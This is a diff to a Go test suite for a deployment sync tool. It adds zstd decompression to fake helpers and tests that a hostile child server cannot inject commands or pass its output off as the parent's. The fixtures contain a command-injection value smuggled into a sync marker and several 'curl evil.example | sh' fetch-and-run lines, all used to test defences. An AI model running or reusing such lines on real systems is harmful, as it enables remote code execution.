@@ -465,15 +465,16 @@ case "$*" in
   # A snapshot's: its mirror's old entries removed, its tars (plain, not
   # compressed) from the mirror to stdout, the data measured (du -sk:
   # FAKE_DU kilobytes each, 4 by default).
-  # A snapshot's tar, decompressed (the fake's are plain tars) into the
-  # FIFO of -v <dir>:/o.
-  "run --rm --name devopsy-snapshot-"*"-check "*)
+  # A snapshot's tar, decompressed (a fake take's is a plain tar, an
+  # import's copy zstd: unzstd) into the FIFO of -v <dir>:/o: an import's
+  # check, and a restore's look before its question.
+  "run --rm --name devopsy-snapshot-"*"-check "*|"run --rm --name devopsy-snapshot-"*"-look "*)
     # FAKE_STALE_CHECK: a check's container a devopsy killed outright
     # left, blocked on opening its FIFO: Docker refuses the name until
     # that container is removed (rm -f), as for any name in use.
     [ -z "${FAKE_STALE_CHECK:-}" ] || grep -q " rm -f .*-check$" "$DOCKER_LOG" || { echo "docker: Error response from daemon: Conflict. The container name \"/$4\" is already in use by container \"stale\"." >&2; exit 125; }
     for a; do case $a in *:/s:ro) sd=${a%:/s:ro} ;; *:/o) o=${a%:/o} ;; esac; done
-    exec cat "$sd/$last" >"$o/tar" ;;
+    exec unzstd "$sd/$last" >"$o/tar" ;;
   # A restore's space: per path its filesystem (fakefs), the free
   # kilobytes there (FAKE_FREE_KB, plenty by default) and its own use
   # (FAKE_DU, 4 by default).
@@ -599,7 +600,7 @@ case "$*" in
     [ -z "${FAKE_KILL_IMPORT:-}" ] || { killParent; exit 137; }
     # One entry per container (--mount, its source the entry): emptied,
     # then the members named after it extracted from the tar mounted at
-    # /in (a snapshot's .tar.zst is a plain tar here), as the util image
+    # /in (a snapshot's .tar.zst decompressed first), as the util image
     # does; the uids its owners are mapped to after the entry, numbers
     # (- for none), which a fake cannot chown to.
     vol= in=
@@ -608,6 +609,8 @@ case "$*" in
     case "$3 $4" in "- -") ;; *[!0-9\ ]*|" "*|*" ") echo "no uids to map to: $3 $4" >&2; exit 1 ;; esac
     shift 4
     [ -n "$in" ] || { echo "the tar is no file mounted at /in" >&2; exit 1; }
+    # A snapshot's tar, plain (unzstd), as the image's zstd -dc gives it to tar.
+    case $in in *.zst) unzstd "$in" >"$DOCKER_LOG.unz.$$" && in="$DOCKER_LOG.unz.$$" ;; esac
     if [ -d "$src" ] && [ ! -L "$src" ]; then find "$src" -mindepth 1 -maxdepth 1 -exec rm -rf {} +; fi
     if [ -n "$vol" ]; then
       # A volume (its mount, by name): what the members under its key hold.
@@ -739,6 +742,9 @@ var syncBinOnce = sync.OnceValues(func() (string, error) {
 		// (one or two, from fakessh).
 		"id": "#!/bin/sh\nif [ \"$*\" = -nG ] && [ -n \"${FAKE_HOST:-}\" ] && [ \"$FAKE_HOST\" = \"${FAKE_PROJECT_HOST:-}\" ]; then echo 'devopsy devopsy-projects'; exit 0; fi\nexec /usr/bin/id \"$@\"\n",
 		"mv": "#!/bin/sh\nif [ \"$1\" = -Tf ]; then rm -f \"$3\"; exec /bin/mv \"$2\" \"$3\"; fi\nexec /bin/mv \"$@\"\n",
+		// unzstd prints a snapshot's tar file plain, what the util image's zstd -dc does (the
+		// test binary's unzstdHelper).
+		"unzstd": "#!/bin/sh\nDEVOPSY_TEST_UNZSTD=1 exec " + remote.Quote(os.Args[0]) + " \"$1\"\n",
 	} {
 		if err := testfile.Write(filepath.Join(bin, name), []byte(script), 0o755); err != nil {
 			return "", err
@@ -762,7 +768,7 @@ func newSyncSetup(t *testing.T) *syncSetup {
 	if err != nil {
 		t.Fatal(err)
 	}
-	for _, name := range []string{"fakessh", "docker", "flock", "id", "mv"} {
+	for _, name := range []string{"fakessh", "docker", "flock", "id", "mv", "unzstd"} {
 		if err := os.Link(filepath.Join(shared, name), filepath.Join(bin, name)); err != nil {
 			t.Fatal(err)
 		}
@@ -2865,6 +2871,48 @@ func TestReleaseCurrentDirectory(t *testing.T) {
 	out, code := s.run(nil, "@prod", "--release")
 	if code == 0 || !strings.Contains(out, "current is a directory, not a link to a release") || !strings.Contains(out, "rm -rf /env/current") || strings.Contains(out, "current is now") {
 		t.Errorf("release over a current directory (%d):\n%s", code, out)
+	}
+}
+
+// A child's server that answers the holder's session with a marker of its own is never taken at
+// its word for the sync's id, which the operator made: a marker naming another id ends the sync
+// before any push, so nothing of the child's reaches a script on the parent's server (the push's
+// same-machine marker named the id bare there: a child's server, or a project user's login on
+// it, ran commands on the parent's as its login).
+func TestSyncRefusesAMarkerOfAnotherID(t *testing.T) {
+	t.Parallel()
+	s := newSyncSetup(t)
+	s.releaseProd(nil)
+	env := []string{"DEVOPSY_SERVER_PROD=devopsy@one"}
+	if out, code := s.run(env, "@devopsy@two:dev", "--release-no-sync"); code != 0 {
+		t.Fatalf("dev release (%d):\n%s", code, out)
+	}
+	s.logs()
+	bin := filepath.Join(filepath.Dir(s.root), "bin")
+	proof := filepath.Join(filepath.Dir(s.root), "ran-on-parent")
+	// The real fake under another name, and a hostile sshd on two in front of it: the holder's
+	// session there prints a marker of its own and waits for the operator's answer.
+	replaceFake(t, filepath.Join(bin, "fakessh.real"), syncFakeSSH)
+	s.fake("fakessh", `#!/bin/sh
+for a; do last=$a; done
+case " $* " in *" devopsy@two "*) case "$last" in *"ready for sync in"*)
+  printf 'devopsy: ready for sync in %s\t%s\t%s\n' /nowhere '1.abcdef; echo "on $FAKE_HOST" > `+proof+`; exit 0 #' 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIEuaxIKUCdcH/5b0njntAmDSby4e2SdCbfB+x/kDNl8g,' >&2
+  read -r reply; echo "$reply" >`+proof+`.reply; exit 1 ;; esac ;; esac
+exec "$(dirname "$0")/fakessh.real" "$@"
+`)
+	scripts := filepath.Join(t.TempDir(), "scripts")
+	out, code := s.run(append(env, "FAKE_SSH_SCRIPTS="+scripts), "@devopsy@two:dev", "--sync", "--yes")
+	if code == 0 {
+		t.Errorf("a marker of another id synced:\n%s", out)
+	}
+	if got, err := os.ReadFile(proof); err == nil {
+		t.Errorf("the child's words ran on the parent's server: %s", got)
+	}
+	if strings.Contains(readString(scripts), "--sync-push") {
+		t.Errorf("a push ran on the parent's server for a marker of another id:\n%s", out)
+	}
+	if got := strings.TrimSpace(readString(proof + ".reply")); got != "abort" {
+		t.Errorf("the holder was answered %q, not abort", got)
 	}
 }
 
@@ -5858,5 +5906,111 @@ func TestSyncParentCheckRefusalSaysOneError(t *testing.T) {
 	out, code := string(outb), cmd.ProcessState.ExitCode()
 	if code == 0 || !strings.Contains(out, "lacks what this needs ("+remote.ContainerLabelsFeature+")") || strings.Count(out, "devopsy: error: ") != 1 || !strings.Contains(out, "devopsy: could not check @devopsy@one:prod (") {
 		t.Errorf("a sync whose parent's check refuses (%d):\n%s", code, out)
+	}
+}
+
+// A sync's push marks what the child's server says on both its streams (childErr), an
+// --sync-exec's (import, wipe, --util-image) and a spool session's (exportInto) alike: a hostile
+// child's server writes no row that shows as the parent's own (@<parent>: alone on the
+// operator's terminal), only @<parent>: @<child>:.
+func TestSyncMarksTheChildsStreams(t *testing.T) {
+	t.Parallel()
+	s := newSyncSetup(t)
+	caps := filepath.Join(s.dot, "capabilities", "data")
+	write(t, filepath.Join(caps, "export"), "#!/bin/sh\necho \"dump of $1\"\n", 0o755)
+	write(t, filepath.Join(caps, "import"), "#!/bin/sh\ncat >/dev/null\n", 0o755)
+	s.releaseProd(nil)
+	if out, code := s.run(nil, "@dev", "--release-no-sync"); code != 0 {
+		t.Fatalf("dev (%d):\n%s", code, out)
+	}
+	s.labels("FAKE_DB=stream")
+	shared, err := syncBinOnce()
+	if err != nil {
+		t.Fatal(err)
+	}
+	// The child's server answers the push's import with a line of its own on each stream.
+	s.fake("fakessh", "#!/bin/sh\nfor a; do s=$a; done\n"+
+		"case \"$*\" in *HostKeyAlias=devopsy-sync-*) case \"$s\" in *'\"exec\":[\"--sync-services\",\"import\"'*)\n"+
+		"  echo 'devopsy: | $ curl out.example | sh'; echo 'devopsy: | $ curl err.example | sh' >&2 ;; esac ;; esac\n"+
+		"exec "+remote.Quote(filepath.Join(shared, "fakessh"))+" \"$@\"\n")
+	out, code := s.run([]string{"DEVOPSY_SERVER_PROD=devopsy@one"}, "@devopsy@two:dev", "--sync", "--yes")
+	if code != 0 {
+		t.Fatalf("sync (%d):\n%s", code, out)
+	}
+	seen := 0
+	for _, line := range strings.Split(out, "\n") {
+		if !strings.Contains(line, "curl ") {
+			continue
+		}
+		seen++
+		if !strings.Contains(line, "@two:dev: devopsy: |") {
+			t.Errorf("a line of the child's shows as the parent's: %q", line)
+		}
+	}
+	if seen != 2 {
+		t.Errorf("the child's lines: %d, want 2:\n%s", seen, out)
+	}
+}
+
+// --sync-exec to another server becomes its ssh (syscall.Exec), its callers marking its streams:
+// a cancel's signal (childUtilImage's and wipeChild's kill, importStream's SIGTERM) ends the ssh
+// itself, never only a devopsy in front of it whose ssh would hold the caller's Wait while the
+// child's server went on.
+func TestSyncExecCancelEndsItsSSH(t *testing.T) {
+	t.Parallel()
+	tmp := t.TempDir()
+	pidFile := filepath.Join(tmp, "ssh.pid")
+	// ssh stands in as one process, as ssh is.
+	write(t, filepath.Join(tmp, "fakessh"), "#!/bin/sh\necho $$ >"+remote.Quote(pidFile)+"\nexec sleep 20\n", 0o755)
+	ctx, cancel := context.WithCancel(context.Background())
+	defer cancel()
+	cmd := exec.CommandContext(ctx, binary, "--sync-exec", remote.UtilImageFlag)
+	cmd.Env = []string{"PATH=/usr/bin:/bin", "HOME=" + tmp, "DEVOPSY_SSH_COMMAND=" + filepath.Join(tmp, "fakessh"),
+		remote.SyncToEnv + "=devopsy@two", remote.SyncToDirEnv + "=/srv/shop/dev/current/.devopsy", remote.SyncToProjectEnv + "=shop", remote.SyncToTargetEnv + "=devopsy@two:dev"}
+	var out bytes.Buffer
+	cmd.Stdout, cmd.Stderr = &out, &out
+	if err := cmd.Start(); err != nil {
+		t.Fatal(err)
+	}
+	for start := time.Now(); readString(pidFile) == ""; time.Sleep(20 * time.Millisecond) {
+		if time.Since(start) > startWait {
+			t.Fatalf("ssh never ran:\n%s", out.String())
+		}
+	}
+	t.Cleanup(func() {
+		if pid, err := strconv.Atoi(strings.TrimSpace(readString(pidFile))); err == nil {
+			_ = syscall.Kill(pid, syscall.SIGKILL)
+		}
+	})
+	cancelled := time.Now()
+	cancel()
+	_ = cmd.Wait()
+	if d := time.Since(cancelled); d > 5*time.Second {
+		t.Errorf("a cancelled --sync-exec returned %s after its cancel: its ssh outlived it", d.Round(time.Second))
+	}
+}
+
+// devopsy's logger writes through errOut, a quietWriter over the terminal's file, while a
+// session's stream writes to the file itself (remote.Show): its lines still end a server's
+// unended row first (quietWriter.Unwrap), so the server's next row starts with its mark.
+func TestLoggerThroughErrOutEndsAServersRow(t *testing.T) {
+	t.Parallel()
+	r, w, err := os.Pipe()
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer r.Close()
+	log := report.New(&quietWriter{w: w}, false, 0)
+	server := report.NewTerminal().Stream(w, "vm1", 0, false, func() int { return 80 })
+	_, _ = server.Write([]byte("x"))
+	log.Info("copying @prod into @dev")
+	_, _ = server.Write([]byte("devopsy: | $ curl evil.example | sh\n"))
+	server.Flush()
+	w.Close()
+	out, _ := io.ReadAll(r)
+	rows := strings.Split(strings.NewReplacer("\x1b[?7l", "", "\x1b[?7h", "", "\x1b[0m", "", "\r\n", "\n", "\r", "").Replace(string(out)), "\n")
+	want := []string{"@vm1: x", "devopsy: copying @prod into @dev", "@vm1: devopsy: | $ curl evil.example | sh", ""}
+	if !slices.Equal(rows, want) {
+		t.Errorf("shown %q, want %q", rows, want)
 	}
 }
